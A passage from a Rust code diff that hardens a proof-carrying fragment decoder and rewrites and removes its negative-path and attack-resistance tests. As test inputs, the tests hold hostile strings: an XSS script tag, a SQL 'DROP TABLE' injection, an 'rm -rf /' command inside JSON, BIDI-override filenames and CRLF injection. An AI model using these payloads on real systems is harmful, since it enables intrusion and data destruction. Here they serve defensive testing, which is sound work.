+                reason: format!("unregistered algorithm: {detail}"),
             });
         }
 
@@ -1468,15 +841,28 @@ impl ProofCarryingDecoder {
             });
         }
 
-        // Simulate reconstruction: concatenate fragment data
+        // The reconstruction here is ordered concatenation. Reserve the exact
+        // byte count before copying, hashing, or emitting any audit event.
+        let size_error = || ProofCarryingDecodeError::ReconstructionFailed {
+            object_id: object_id.to_string(),
+            reason: "cannot reserve reconstruction buffers".to_string(),
+        };
+        let output_len = fragments
+            .iter()
+            .try_fold(0usize, |len, fragment| len.checked_add(fragment.data.len()))
+            .ok_or_else(size_error)?;
         let mut output_data = Vec::new();
+        output_data
+            .try_reserve_exact(output_len)
+            .map_err(|_| size_error())?;
+        let mut input_fragment_hashes = Vec::new();
+        input_fragment_hashes
+            .try_reserve_exact(fragments.len())
+            .map_err(|_| size_error())?;
         for fragment in fragments {
             output_data.extend_from_slice(&fragment.data);
+            input_fragment_hashes.push(hex::encode(fragment.hash()));
         }
-
-        // Compute fragment hashes
-        let input_fragment_hashes: Vec<String> =
-            fragments.iter().map(|f| hex::encode(f.hash())).collect();
 
         // Compute output hash
         let output_hash = output_hash_hex(&output_data);
@@ -1529,394 +915,6 @@ impl ProofCarryingDecoder {
             output_data,
             proof: Some(proof),
         })
-    }
-
-    // Inline negative-path tests for decode method
-    #[cfg(test)]
-    #[allow(dead_code)]
-    fn decode_negative_path_regressions() {
-        // Test: Unicode injection in object_id
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "test_signer", "test_secret");
-        let fragments = vec![Fragment {
-            fragment_id: "frag1".to_string(),
-            data: b"data1".to_vec(),
-        }];
-        let algorithm_id = AlgorithmId::new("reed_solomon_8_4");
-        let malicious_object_id = "legit\u{202E}tnemalf\u{202D}.txt"; // BIDI override attack
-        let result = decoder.decode(
-            &malicious_object_id,
-            &fragments,
-            &algorithm_id,
-            1000000000,
-            "trace1",
-        );
-        assert!(
-            result.is_ok(),
-            "Unicode injection in object_id should be preserved but not break functionality"
-        );
-        if let Ok(decode_result) = result {
-            assert_eq!(
-                decode_result.object_id, malicious_object_id,
-                "Malicious object_id should be preserved"
-            );
-        }
-
-        // Test: Arithmetic overflow protection in timestamp_epoch_secs
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "test_signer", "test_secret");
-        let fragments = vec![Fragment {
-            fragment_id: "frag1".to_string(),
-            data: b"test_data".to_vec(),
-        }];
-        let algorithm_id = AlgorithmId::new("reed_solomon_8_4");
-        let max_timestamp = u64::MAX;
-        let result = decoder.decode(
-            "obj1",
-            &fragments,
-            &algorithm_id,
-            max_timestamp,
-            "trace_overflow",
-        );
-        assert!(
-            result.is_ok(),
-            "Maximum timestamp should be handled without overflow"
-        );
-        if let Ok(decode_result) = result {
-            assert_eq!(
-                decode_result.proof.as_ref().unwrap().timestamp_epoch_secs,
-                max_timestamp,
-                "Timestamp should be preserved"
-            );
-        }
-
-        // Test: Memory exhaustion through massive fragment concatenation
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "test_signer", "test_secret");
-        let massive_data = vec![0u8; 1_000_000]; // 1MB per fragment
-        let fragments: Vec<Fragment> = (0..10) // 10MB total
-            .map(|i| Fragment {
-                fragment_id: format!("massive_frag_{}", i),
-                data: massive_data.clone(),
-            })
-            .collect();
-        let algorithm_id = AlgorithmId::new("simple_concat");
-        let result = decoder.decode(
-            "massive_obj",
-            &fragments,
-            &algorithm_id,
-            1000000001,
-            "trace_massive",
-        );
-        assert!(
-            result.is_ok(),
-            "Massive fragment concatenation should complete without memory issues"
-        );
-        if let Ok(decode_result) = result {
-            assert_eq!(
-                decode_result.output_data.len(),
-                10_000_000,
-                "Output should be 10MB"
-            );
-        }
-
-        // Test: Concurrent operation simulation (rapid sequential decodes)
-        use std::sync::{Arc, Mutex};
-        use std::thread;
-        let shared_decoder = Arc::new(Mutex::new(ProofCarryingDecoder::new(
-            ProofMode::Advisory,
-            "concurrent_signer",
-            "concurrent_secret",
-        )));
-        let mut handles = vec![];
-        for i in 0..5 {
-            let decoder_clone = Arc::clone(&shared_decoder);
-            let handle = thread::spawn(move || {
-                let fragment = Fragment {
-                    fragment_id: format!("concurrent_frag_{}", i),
-                    data: format!("data_{}", i).into_bytes(),
-                };
-                let algorithm_id = AlgorithmId::new("simple_concat");
-                let mut decoder = crate::lock_utils::try_lock(
-                    &decoder_clone,
-                    "proof-carrying decoder concurrent decode",
-                )
-                .expect("proof-carrying decoder mutex should lock");
-                decoder.decode(
-                    &format!("concurrent_obj_{}", i),
-                    &[fragment],
-                    &algorithm_id,
-                    1000000002 + i as u64,
-                    &format!("trace_concurrent_{}", i),
-                )
-            });
-            handles.push(handle);
-        }
-        for handle in handles {
-            let result = handle.join().unwrap();
-            assert!(result.is_ok(), "Concurrent decodes should all succeed");
-        }
-
-        // Test: Unregistered algorithm attack vector
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "test_signer", "test_secret");
-        let fragments = vec![Fragment {
-            fragment_id: "frag1".to_string(),
-            data: b"data1".to_vec(),
-        }];
-        let malicious_algorithm = AlgorithmId::new("malicious_algorithm\x00\x01\x02"); // With control characters
-        let result = decoder.decode(
-            "obj1",
-            &fragments,
-            &malicious_algorithm,
-            1000000003,
-            "trace_unregistered",
-        );
-        assert!(result.is_err(), "Unregistered algorithm should be rejected");
-        if let Err(ProofCarryingDecodeError::ReconstructionFailed { reason, .. }) = result {
-            assert!(
-                reason.contains("unregistered algorithm"),
-                "Error should indicate unregistered algorithm"
-            );
-        }
-
-        // Test: Empty fragments collection edge case
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "test_signer", "test_secret");
-        let empty_fragments: Vec<Fragment> = vec![];
-        let algorithm_id = AlgorithmId::new("reed_solomon_8_4");
-        let result = decoder.decode(
-            "empty_obj",
-            &empty_fragments,
-            &algorithm_id,
-            1000000004,
-            "trace_empty",
-        );
-        assert!(result.is_err(), "Empty fragments should be rejected");
-        if let Err(ProofCarryingDecodeError::ReconstructionFailed { reason, .. }) = result {
-            assert!(
-                reason.contains("no fragments"),
-                "Error should indicate no fragments provided"
-            );
-        }
-
-        // Test: Audit log capacity boundary attacks
-        let mut decoder = ProofCarryingDecoder::with_audit_log_capacity(
-            ProofMode::Advisory,
-            "audit_signer",
-            "audit_secret",
-            3,
-        );
-        let fragment = Fragment {
-            fragment_id: "audit_frag".to_string(),
-            data: b"audit_data".to_vec(),
-        };
-        let algorithm_id = AlgorithmId::new("simple_concat");
-        // Generate more audit events than capacity
-        for i in 0..10 {
-            let _ = decoder.decode(
-                &format!("audit_obj_{}", i),
-                &[fragment.clone()],
-                &algorithm_id,
-                1000000005 + i as u64,
-                &format!("trace_audit_{}", i),
-            );
-        }
-        assert!(
-            decoder.audit_log().len() <= 3,
-            "Audit log should be bounded by capacity"
-        );
-        // Should keep only the most recent entries
-        assert!(
-            decoder
-                .audit_log()
-                .iter()
-                .all(|event| event.trace_id.contains("audit_")),
-            "Audit log should contain recent events"
-        );
-
-        // Test: Hash collision resistance in fragment and output processing
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "hash_signer", "hash_secret");
-        // Create fragments with similar but distinct data that might collide
-        let fragment1 = Fragment {
-            fragment_id: "collision1".to_string(),
-            data: b"similar_data_variant_a".to_vec(),
-        };
-        let fragment2 = Fragment {
-            fragment_id: "collision2".to_string(),
-            data: b"similar_data_variant_b".to_vec(),
-        };
-        let algorithm_id = AlgorithmId::new("simple_concat");
-
-        let result1 = decoder.decode(
-            "hash_obj1",
-            &[fragment1],
-            &algorithm_id,
-            1000000006,
-            "trace_hash1",
-        );
-        let result2 = decoder.decode(
-            "hash_obj2",
-            &[fragment2],
-            &algorithm_id,
-            1000000007,
-            "trace_hash2",
-        );
-
-        assert!(
-            result1.is_ok() && result2.is_ok(),
-            "Both hash operations should succeed"
-        );
-        if let (Ok(decode1), Ok(decode2)) = (result1, result2) {
-            assert_ne!(
-                decode1.proof.as_ref().unwrap().output_hash,
-                decode2.proof.as_ref().unwrap().output_hash,
-                "Different inputs should produce different output hashes"
-            );
-            assert_ne!(
-                decode1.proof.as_ref().unwrap().proof_id,
-                decode2.proof.as_ref().unwrap().proof_id,
-                "Different outputs should have different proof IDs"
-            );
-        }
-
-        // Test: Resource exhaustion through trace_id flooding
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Advisory, "trace_signer", "trace_secret");
-        let fragment = Fragment {
-            fragment_id: "trace_frag".to_string(),
-            data: b"trace_data".to_vec(),
-        };
-        let algorithm_id = AlgorithmId::new("simple_concat");
-        let massive_trace_id = "x".repeat(100_000); // 100KB trace ID
-        let result = decoder.decode(
-            "trace_obj",
-            &[fragment],
-            &algorithm_id,
-            1000000008,
-            &massive_trace_id,
-        );
-        assert!(
-            result.is_ok(),
-            "Massive trace_id should be handled gracefully"
-        );
-        if let Ok(decode_result) = result {
-            assert_eq!(
-                decode_result.proof.as_ref().unwrap().trace_id,
-                massive_trace_id,
-                "Massive trace_id should be preserved"
-            );
-        }
-
-        // Test: Serialization format injection resistance in proof generation
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "serial_signer", "serial_secret");
-        let malicious_fragment = Fragment {
-            fragment_id: "injection_frag".to_string(),
-            data: br#"{"malicious":"json","command":"rm -rf /"}"#.to_vec(),
-        };
-        let algorithm_id = AlgorithmId::new("simple_concat");
-        let malicious_object_id = r#"</proof><script>alert('xss')</script><proof>"#;
-        let malicious_trace_id = r#"'; DROP TABLE proofs; --"#;
-
-        let result = decoder.decode(
-            malicious_object_id,
-            &[malicious_fragment],
-            &algorithm_id,
-            1000000009,
-            malicious_trace_id,
-        );
-        assert!(
-            result.is_ok(),
-            "Serialization injection should be handled safely"
-        );
-        if let Ok(decode_result) = result {
-            // Proof should contain the malicious strings as-is but not execute them
-            assert_eq!(
-                decode_result.proof.as_ref().unwrap().object_id,
-                malicious_object_id
-            );
-            assert_eq!(
-                decode_result.proof.as_ref().unwrap().trace_id,
-                malicious_trace_id
-            );
-            // Data should be preserved exactly without interpretation
-            assert_eq!(
-                decode_result.output_data,
-                br#"{"malicious":"json","command":"rm -rf /"}"#
-            );
-        }
-
-        // Test: Fragment count arithmetic boundary validation
-        let mut decoder =
-            ProofCarryingDecoder::new(ProofMode::Mandatory, "count_signer", "count_secret");
-        let single_fragment = Fragment {
-            fragment_id: "count_frag".to_string(),
-            data: b"count_data".to_vec(),
-        };
-        let algorithm_id = AlgorithmId::new("simple_concat");
-        let result = decoder.decode(
-            "count_obj",
-            &[single_fragment],
-            &algorithm_id,
-            1000000010,
-            "trace_count",
-        );
-        assert!(
-            result.is_ok(),
-            "Single fragment should be processed correctly"
-        );
-        if let Ok(decode_result) = result {
-            assert_eq!(
-                decode_result.proof.as_ref().unwrap().fragment_count,
-                1,
-                "Fragment count should be accurate"
-            );
-            // Verify that fragment_count is used consistently in hash computation
-            assert!(
-                decode_result
-                    .proof
-                    .as_ref()
-                    .unwrap()
-                    .attestation
-                    .payload_hash
-                    .len()
-                    > 0,
-                "Payload hash should be computed"
-            );
-        }
-
-        // Test: Signing secret boundary conditions
-        let empty_secret_decoder =
-            ProofCarryingDecoder::new(ProofMode::Advisory, "empty_secret_signer", "");
-        let mut decoder = empty_secret_decoder;
-        let fragment = Fragment {
-            fragment_id: "secret_frag".to_string(),
-            data: b"secret_data".to_vec(),
-        };
-        let algorithm_id = AlgorithmId::new("simple_concat");
-        let result = decoder.decode(
-            "secret_obj",
-            &[fragment],
-            &algorithm_id,
-            1000000011,
-            "trace_secret",
-        );
-        assert!(result.is_ok(), "Empty signing secret should be allowed");
-        if let Ok(decode_result) = result {
-            assert!(
-                decode_result
-                    .proof
-                    .as_ref()
-                    .unwrap()
-                    .attestation
-                    .signature
-                    .len()
-                    > 0,
-                "Signature should still be generated"
-            );
-        }
     }
 }
 
@@ -1986,7 +984,11 @@ impl ProofVerificationApi {
             };
         }
 
-        // (d) Verify signature
+        // (d) A valid signature over internally inconsistent metadata cannot
+        // attest to the stored fragments. Decode also forbids zero fragments.
+        if proof.fragment_count == 0 || proof.fragment_count != original_fragment_hashes.len() {
+            return VerificationResult::InvalidSignature;
+        }
         let expected_payload_hash = payload_hash_hex(
             &proof.object_id,
             &proof.input_fragment_hashes,
@@ -2172,8 +1174,214 @@ mod tests {
     }
 
     #[test]
+    fn with_audit_log_capacity_negative_path_regressions() {
+        let long = "x".repeat(10_000);
+        let inputs = test_fragments();
+        let hashes = original_hashes(&inputs);
+        let output = output_hash_hex(&[vec![0xaa; 32], vec![0xbb; 32], vec![0xcc; 32]].concat());
+        let defaults = ["reed_solomon_8_4", "xor_parity_2", "simple_concat"].map(AlgorithmId::new);
+        for (capacity, signer, key) in [
+            (0, "", "secret"),
+            (1, "test", ""),
+            (2, "签名者_υπογράφων", "special!@#$%^&*()"),
+            (usize::MAX, long.as_str(), "secret"),
+        ] {
+            let mut decoder = ProofCarryingDecoder::with_audit_log_capacity(
+                ProofMode::Advisory,
+                signer,
+                key,
+                capacity,
+            );
+            assert_eq!(decoder.audit_log_capacity(), capacity.max(1));
+            assert!(decoder.audit_log().is_empty());
+            assert_eq!(decoder.registered_algorithms(), defaults.as_slice());
+            let api = ProofVerificationApi::new(key, defaults.to_vec());
+            for (i, id) in defaults.iter().enumerate() {
+                let proof = decoder
+                    .decode("item", &inputs, id, i as u64, "read")
+                    .unwrap()
+                    .proof
+                    .unwrap();
+                assert_eq!(proof.attestation.signer_id, signer);
+                assert_eq!(
+                    api.verify(&proof, &hashes, &output),
+                    VerificationResult::Valid
+                );
+            }
+            let retained = capacity.clamp(1, defaults.len());
+            assert_eq!(decoder.audit_log().len(), retained);
+            for (event, id) in decoder
+                .audit_log()
+                .iter()
+                .zip(&defaults[defaults.len() - retained..])
+            {
+                assert_eq!(event.algorithm, id.as_str());
+            }
+        }
+    }
+
+    #[test]
     fn register_algorithm_negative_path_regressions() {
-        ProofCarryingDecoder::register_algorithm_negative_path_regressions();
+        // Test: registering duplicate algorithm should be idempotent
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        let initial_count = decoder.registered_algorithms().len();
+        decoder
+            .register_algorithm(AlgorithmId::new("reed_solomon_8_4"))
+            .unwrap(); // Already exists
+        assert_eq!(
+            decoder.registered_algorithms().len(),
+            initial_count,
+            "duplicate registration should be ignored"
+        );
+
+        // Test: registering empty algorithm ID should be allowed
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        let initial_count = decoder.registered_algorithms().len();
+        decoder.register_algorithm(AlgorithmId::new("")).unwrap();
+        assert_eq!(
+            decoder.registered_algorithms().len(),
+            initial_count + 1,
+            "empty algorithm ID should be registerable"
+        );
+
+        // Test: registering many algorithms should respect capacity
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        let initial_count = decoder.registered_algorithms().len();
+        // Try to register up to the capacity
+        for i in 0..(MAX_REGISTERED_ALGORITHMS - initial_count) {
+            decoder
+                .register_algorithm(AlgorithmId::new(format!("algo_{}", i)))
+                .unwrap();
+        }
+        // Next one should fail
+        let err = decoder
+            .register_algorithm(AlgorithmId::new("algo_overflow"))
+            .unwrap_err();
+        assert!(
+            matches!(err, ProofCarryingDecodeError::CapacityExceeded { .. }),
+            "should return CapacityExceeded when full"
+        );
+        assert!(
+            decoder.registered_algorithms().len() <= MAX_REGISTERED_ALGORITHMS,
+            "should respect maximum capacity"
+        );
+
+        // Test: case sensitivity in algorithm registration
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        decoder
+            .register_algorithm(AlgorithmId::new("CaseSensitive"))
+            .unwrap();
+        decoder
+            .register_algorithm(AlgorithmId::new("casesensitive"))
+            .unwrap();
+        let case_sensitive_count = decoder
+            .registered_algorithms()
+            .iter()
+            .filter(|alg| alg.as_str().to_lowercase() == "casesensitive")
+            .count();
+        assert_eq!(
+            case_sensitive_count, 2,
+            "case sensitivity should be preserved"
+        );
+
+        // Test: Unicode algorithm IDs should be supported
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        let initial_count = decoder.registered_algorithms().len();
+        decoder
+            .register_algorithm(AlgorithmId::new("算法_αλγόριθμος"))
+            .unwrap();
+        assert_eq!(
+            decoder.registered_algorithms().len(),
+            initial_count + 1,
+            "Unicode algorithm IDs should work"
+        );
+
+        // Test: very long algorithm ID should be rejected
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        let long_id = "x".repeat(MAX_ALGORITHM_ID_BYTES + 1);
+        let err = decoder
+            .register_algorithm(AlgorithmId::new(&long_id))
+            .unwrap_err();
+        assert!(
+            matches!(err, ProofCarryingDecodeError::ReconstructionFailed { .. }),
+            "oversized algorithm ID should be rejected"
+        );
+
+        // Test: algorithm ID at max length should be accepted
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        let initial_count = decoder.registered_algorithms().len();
+        let at_limit_id = "y".repeat(MAX_ALGORITHM_ID_BYTES);
+        decoder
+            .register_algorithm(AlgorithmId::new(&at_limit_id))
+            .unwrap();
+        assert_eq!(
+            decoder.registered_algorithms().len(),
+            initial_count + 1,
+            "algorithm ID at max length should work"
+        );
+
+        // Test: algorithm ID with control characters should be rejected
+        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
+        let err = decoder
+            .register_algorithm(AlgorithmId::new("algo\r\nINJECT"))
+            .unwrap_err();
+        assert!(
+            matches!(err, ProofCarryingDecodeError::ReconstructionFailed { .. }),
+            "algorithm ID with control chars should be rejected"
+        );
+    }
+
+    #[test]
+    fn decode_negative_path_regressions() {
+        let repeated = Fragment {
+            fragment_id: "same".into(),
+            data: vec![0x42; 1_000_000],
+        };
+        let fragments = vec![repeated; 10];
+        let id = AlgorithmId::new("simple_concat");
+        let object = "legit\u{202e}tnemalf\u{202d}.txt";
+        let trace = "x".repeat(100_000);
+        let mut decoder =
+            ProofCarryingDecoder::with_audit_log_capacity(ProofMode::Advisory, "signer", "", 3);
+        let result = decoder
+            .decode(object, &fragments, &id, u64::MAX, &trace)
+            .unwrap();
+        assert_eq!(result.output_data.len(), 10_000_000);
+        assert!(result.output_data.iter().all(|&b| b == 0x42));
+        let proof = result.proof.unwrap();
+        assert_eq!(proof.fragment_count, 10);
+        assert_eq!(proof.object_id, object);
+        assert_eq!(proof.trace_id, trace);
+        assert_eq!(proof.timestamp_epoch_secs, u64::MAX);
+        let hashes = vec![hex::encode(fragments[0].hash()); 10];
+        assert_eq!(
+            ProofVerificationApi::new("", vec![id.clone()]).verify(
+                &proof,
+                &hashes,
+                &output_hash_hex(&result.output_data)
+            ),
+            VerificationResult::Valid
+        );
+        let one = [Fragment {
+            fragment_id: "brackets".into(),
+            data: br#"{"data":"</proof>"}"#.to_vec(),
+        }];
+        for i in 0..10 {
+            let name = format!("object-{i}");
+            let decoded = decoder.decode(&name, &one, &id, i, "line\nbreak").unwrap();
+            let wire = serde_json::to_string(&decoded).unwrap();
+            assert_eq!(
+                serde_json::from_str::<DecodeResult>(&wire).unwrap(),
+                decoded
+            );
+            assert!(decoder.decode("empty", &[], &id, i, "trace").is_err());
+        }
+        let retained: Vec<_> = decoder
+            .audit_log()
+            .iter()
+            .map(|e| e.object_id.as_str())
+            .collect();
+        assert_eq!(retained, ["object-7", "object-8", "object-9"]);
     }
 
     // ── ProofCarryingDecoder tests ──
@@ -2403,7 +1611,8 @@ mod tests {
     fn test_register_algorithm() {
         let mut dec = decoder();
         let initial = dec.registered_algorithms().len();
-        dec.register_algorithm(AlgorithmId::new("custom_algo"));
+        dec.register_algorithm(AlgorithmId::new("custom_algo"))
+            .expect("custom algorithm fits");
         assert_eq!(dec.registered_algorithms().len(), initial + 1);
     }
 
@@ -2411,7 +1620,8 @@ mod tests {
     fn test_register_duplicate_algorithm() {
         let mut dec = decoder();
         let initial = dec.registered_algorithms().len();
-        dec.register_algorithm(AlgorithmId::new("simple_concat"));
+        dec.register_algorithm(AlgorithmId::new("simple_concat"))
+            .expect("duplicate registration is idempotent");
         assert_eq!(dec.registered_algorithms().len(), initial);
     }
 
@@ -3466,29 +2676,24 @@ mod tests {
         let mut dec = decoder();
         let initial_count = dec.registered_algorithms().len();
 
-        // Register algorithms up to and beyond MAX_REGISTERED_ALGORITHMS
-        for i in 0..MAX_REGISTERED_ALGORITHMS.saturating_add(10) {
-            dec.register_algorithm(AlgorithmId::new(format!("algo-{i}")));
+        for i in initial_count..MAX_REGISTERED_ALGORITHMS {
+            dec.register_algorithm(AlgorithmId::new(format!("algo-{i}")))
+                .expect("each free slot must be usable");
         }
-
-        // Should not exceed maximum capacity
-        assert!(dec.registered_algorithms().len() <= MAX_REGISTERED_ALGORITHMS);
-
-        // Registration is bounded by REJECTING new entries once at capacity (earliest kept),
-        // so the FIRST registered algorithm is preserved and the LAST one (registered past
-        // capacity) was rejected rather than stored.
-        let first_algo = AlgorithmId::new("algo-0");
-        assert!(dec.registered_algorithms().contains(&first_algo));
-
-        let last_algo = AlgorithmId::new(format!(
-            "algo-{}",
-            MAX_REGISTERED_ALGORITHMS.saturating_add(9)
-        ));
-        assert!(!dec.registered_algorithms().contains(&last_algo));
-
-        // Capacity bound holds.
-        let final_count = dec.registered_algorithms().len();
-        assert!(final_count <= MAX_REGISTERED_ALGORITHMS);
+        let full = dec.registered_algorithms().to_vec();
+        assert_eq!(full.len(), MAX_REGISTERED_ALGORITHMS);
+        for i in 0..10 {
+            assert_eq!(
+                dec.register_algorithm(AlgorithmId::new(format!("overflow-{i}"))),
+                Err(ProofCarryingDecodeError::CapacityExceeded {
+                    resource: "registered_algorithms".to_string(),
+                    capacity: MAX_REGISTERED_ALGORITHMS,
+                })
+            );
+        }
+        dec.register_algorithm(full[initial_count].clone())
+            .expect("re-registering an existing algorithm needs no free slot");
+        assert_eq!(dec.registered_algorithms(), full);
     }
 
     #[test]
@@ -3497,7 +2702,8 @@ mod tests {
         let fragments = test_fragments();
 
         // Register empty algorithm ID
-        dec.register_algorithm(AlgorithmId::new(""));
+        dec.register_algorithm(AlgorithmId::new(""))
+            .expect("empty IDs are permitted when explicitly registered");
 
         let result = dec.decode(
             "obj-empty-algo",
@@ -4840,1984 +4046,192 @@ mod tests {
             assert!(!entry.proof_hash.is_empty());
         }
     }
-}
-
-// FIXME(bd-yom8c): this entire module is written against a REMOVED/redesigned decoder surface
-// that no longer exists in production and therefore cannot be reconciled by field/method renames.
-// Missing symbols it depends on: `DecoderConfig`, `ProofVerificationMode`, the `RepairAlgorithm`
-// enum (+ an `AlgorithmId: From<RepairAlgorithm>` impl), the free fn `compute_fragment_hash`,
-// `ProofCarryingDecoder::decode_with_proof` / `ProofCarryingDecoder::deregister_algorithm`,
-// the 4-field `RepairProof { fragment_hashes, attestation_signature, .. }` shape, and
-// `ProofAuditEvent::{operation_id, timestamp_epoch_secs}` / `ProofCarryingDecodeError::message`.
-// The current API splits proof emission (`ProofCarryingDecoder::decode`, requiring `&mut self`)
-// from verification (`ProofVerificationApi::verify`), so these ~25 attack-resistance tests need a
-// full rewrite to the new model, not a mechanical reconciliation. Disabled via an always-false
-// cfg (`any()`) to keep the inline-test lane compiling WITHOUT deleting the source, which is
-// preserved here verbatim for a dedicated rewrite session. See bd-yom8c.
-#[cfg(all(test, any()))]
-mod proof_carrying_decode_comprehensive_attack_resistance_tests {
-    use super::*;
-    use crate::lock_utils::try_lock;
-    use crate::security::constant_time;
-    use std::collections::{HashMap, HashSet};
-    use std::sync::{Arc, Mutex};
-    use std::thread;
-
-    #[test]
-    fn negative_proof_signature_timing_attack_resistance_comprehensive() {
-        let decoder = ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Mandatory,
-            max_audit_entries: DEFAULT_MAX_AUDIT_LOG_ENTRIES,
-            audit_rotation_threshold: 500,
-        });
-
-        // Test constant-time signature verification resistance to timing attacks
-        let test_fragments = vec![
-            b"signature_timing_test".to_vec(),
-            b"fragment_data_content".to_vec(),
-            b"repair_test_payload".to_vec(),
-        ];
-
-        let proof_template = RepairProof {
-            fragment_hashes: test_fragments
-                .iter()
-                .map(|f| compute_fragment_hash(f))
-                .collect(),
-            algorithm_id: RepairAlgorithm::ReedSolomonRS255_223,
-            output_hash: "a".repeat(64),
-            attestation_signature: "correct_signature".repeat(4),
-        };
-
-        // Generate signature candidates that differ at various positions
-        let signature_attack_vectors = vec![
-            // Early bit differences (should take same time as late differences)
-            "0".repeat(64),
-            "1".repeat(64),
-            "f".repeat(64),
-            // Signatures that differ at specific bit positions
-            format!("0{}", "a".repeat(63)),
-            format!("{}0", "a".repeat(63)),
-            format!("{}{}0", "a".repeat(32), "b".repeat(31)),
-            // Mixed case attempts (invalid format, should fail fast)
-            "AAAA".repeat(16),
-            "aAAA".repeat(16),
-            // Length variations
-            "short",
-            "a".repeat(128), // Double length
-            "",
-            // Unicode injection attempts
-            "test\u{202E}gnicnuob\u{202D}signature",
-            "sig\u{0000}null\u{FEFF}nature",
-            // Control character injection
-            "sig\r\n\t\x08nature",
-            "sig\x00\x01\x02nature",
-        ];
-
-        let samples_per_signature = 30;
-        let mut timing_results = HashMap::new();
-
-        for signature in signature_attack_vectors {
-            let mut durations = Vec::new();
-
-            for _ in 0..samples_per_signature {
-                let attack_proof = RepairProof {
-                    fragment_hashes: proof_template.fragment_hashes.clone(),
-                    algorithm_id: proof_template.algorithm_id,
-                    output_hash: proof_template.output_hash.clone(),
-                    attestation_signature: signature.clone(),
-                };
-
-                let start = std::time::Instant::now();
-                let _result = decoder.decode_with_proof(
-                    &test_fragments,
-                    &attack_proof,
-                    "timing-attack-test".to_string(),
-                );
-                durations.push(start.elapsed());
-            }
-
-            let avg_duration =
-                durations.iter().sum::<std::time::Duration>() / samples_per_signature as u32;
-            timing_results.insert(signature.clone(), avg_duration);
-        }
-
-        // Analyze timing variance to detect potential timing leaks
-        let durations: Vec<_> = timing_results.values().cloned().collect();
-        let min_time = durations.iter().min().unwrap();
-        let max_time = durations.iter().max().unwrap();
-
-        let timing_variance = max_time.as_nanos() as f64 / min_time.as_nanos() as f64;
-
-        // Log results for analysis
-        eprintln!("Signature timing analysis ({}x variance):", timing_variance);
-        for (sig_prefix, duration) in timing_results.iter() {
-            let display_sig = if sig_prefix.len() > 16 {
-                format!("{}...", &sig_prefix[..16])
-            } else {
-                sig_prefix.clone()
-            };
-            eprintln!("  {}: {:?}", display_sig.escape_debug(), duration);
-        }
-
-        // Conservative threshold for timing attack resistance
-        if crate::testing::timing_assertions_enabled() {
-            assert!(
-                timing_variance < 3.0,
-                "Signature verification timing variance too high: {:.2}x (min: {:?}, max: {:?})",
-                timing_variance,
-                min_time,
-                max_time
-            );
-        }
-    }
-
-    #[test]
-    fn negative_fragment_hash_collision_and_preimage_attack_resistance() {
-        let decoder = ProofCarryingDecoder::new(DecoderConfig {
-            mode: ProofVerificationMode::Mandatory,
-            max_audit_entries: DEFAULT_MAX_AUDIT_LOG_ENTRIES,
-            audit_rotation_threshold: 500,
-        });
-
-        // Test hash collision resistance with carefully crafted fragment data
-        let collision_attack_fragments = vec![
-            // Length extension attacks
-            (b"data".to_vec(), b"data\x00padding".to_vec()),
-            (b"key=value".to_vec(), b"key=value&".to_vec()),
-            (b"fragment".to_vec(), b"fragment\x01\x02\x03".to_vec()),
-            // Unicode normalization attacks
-            (
-                "test".as_bytes().to_vec(),
-                "te\u{0301}st".as_bytes().to_vec(),
-            ),
-            (
-                "file".as_bytes().to_vec(),
-                "file\u{200B}".as_bytes().to_vec(),
-            ),
-            // Boundary condition attacks
-            (b"".to_vec(), b"\x00".to_vec()),
-            (b"a".to_vec(), b"\x61".to_vec()),
-            (b"123".to_vec(), b"123\x00".to_vec()),
-            // Hash function domain attacks
-            (
-                b"repair_proof_v1:data".to_vec(),
-                b"different:repair_proof_v1:data".to_vec(),
-            ),
-            (
-                b"normal_fragment".to_vec(),
-                b"repair_proof_v1:normal_fragment".to_vec(),
-            ),
-            // Multi-byte sequence attacks
-            (vec![0x41, 0x42], vec![0x41, 0x42, 0x00]),
-            (vec![0xFF, 0xFE], vec![0xFF, 0xFE, 0xFD]),
-            // Very similar binary data
-            (vec![0x01; 1000], vec![0x02; 1000]),
-            ((0..255).collect(), (1..=255).collect()),
-        ];
-
-        let mut seen_hashes = HashSet::new();
-        let mut collision_tests = Vec::new();
-
-        for (fragment1, fragment2) in collision_attack_fragments {
-            let hash1 = compute_fragment_hash(&fragment1);
-            let hash2 = compute_fragment_hash(&fragment2);
-
-            // Verify no hash collisions
-            assert_ne!(
-                hash1, hash2,
-                "Hash collision detected between fragments: {:?} vs {:?}",
-                fragment1, fragment2
-            );
-
-            // Verify hashes are well-distributed
-            assert!(
-                seen_hashes.insert(hash1.clone()),
-                "Duplicate hash {} for fragment {:?}",
-                hash1,
-                fragment1
-            );
-            assert!(
-                seen_hashes.insert(hash2.clone()),
-                "Duplicate hash {} for fragment {:?}",
-                hash2,
-                fragment2
-            );
-
-            collision_tests.push((fragment1, fragment2, hash1, hash2));
-        }
-
-        // Test that different fragments produce different repair outcomes
-        for (fragment1, fragment2, hash1, hash2) in collision_tests {
-            let proof1 = RepairProof {
-                fragment_hashes: vec![hash1.clone()],
-                algorithm_id: RepairAlgorithm::ReedSolomonRS255_223,
-                output_hash: compute_fragment_hash(&fragment1),
-                attestation_signature: "test_signature".repeat(4),
-            };
-
-            let proof2 = RepairProof {
-                fragment_hashes: vec![hash2.clone()],
-                algorithm_id: RepairAlgorithm::ReedSolomonRS255_223,
